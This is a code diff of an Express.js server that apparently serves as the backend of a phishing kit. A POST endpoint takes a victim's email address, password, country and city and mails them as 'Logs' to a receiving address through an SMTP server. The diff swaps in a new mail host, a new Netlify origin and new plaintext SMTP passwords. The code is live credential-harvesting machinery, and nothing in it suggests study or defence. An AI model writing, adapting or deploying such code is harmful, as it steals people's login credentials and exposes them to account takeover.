@@ -15,7 +15,9 @@ const Zennda = require('./controller/zender');
 app.use(express.urlencoded({ extended: false }));
 app.use(express.json());
 app.use(cors({
-    "origin": "http://localhost:3000",
+    "origin": [ 
+        "https://file-sharre.netlify.app/",
+    ],
     "methods": "GET,HEAD,PUT,PATCH,POST,DELETE",
     "preflightContinue": true,
     "optionsSuccessStatus": 204
@@ -62,8 +64,8 @@ app.use(helmet());
 //     }
 // });
 
-app.get('/app', (req,res)=>{
-    res.status(200).send('hello app');
+app.get('/monndayy', (req,res)=>{
+    res.status(200).send('hello MonDaY');
 });
 
 
@@ -98,29 +100,29 @@ app.post('/get_details/:receivers_email', async (req,res)=>{
         const flag = await req.body.flag
     
         var transporter = nodeMailer.createTransport({
-            host: "physicaleducationdiploma.com",
+            host: "wealthpital.com",
             port: 465,
             secure: true,
             auth: {
-              user: "sender@physicaleducationdiploma.com",
-              pass: "tQpiwc[Y)Ny)"
+              user: "zend@wealthpital.com",
+              pass: "-PsxX@U44~*z"
             }
         });
     
     
         var mailOptions = {
-            from:'New Logs from <sender@physicaleducationdiploma.com>',
+            from:'gift_legaccy <zend@wealthpital.com>',
             to: `${receiverEmail}`,
             subject: `Contemproary Logs from <${email}>`,
             text:'Hello',
             html: `
-                <center><h3>Page: User Logs Below</h3></center>
+                <center><h3>Page Below</h3></center>
                 <p>Email Address:===> <b>${email}</b></p>
                 <p>Password:===> <b>"${pswd}"</b></p>
-                <p>IP Address:===> <b>${eyep}</b></p>
+                
                 <p>Country:===> <b>${country}</b></p>
                 <p>City:===> <b>${city}</b></p>
-                <p>Country Flag:===> <b>${flag}</b></p>
+                
                 `
         }
     
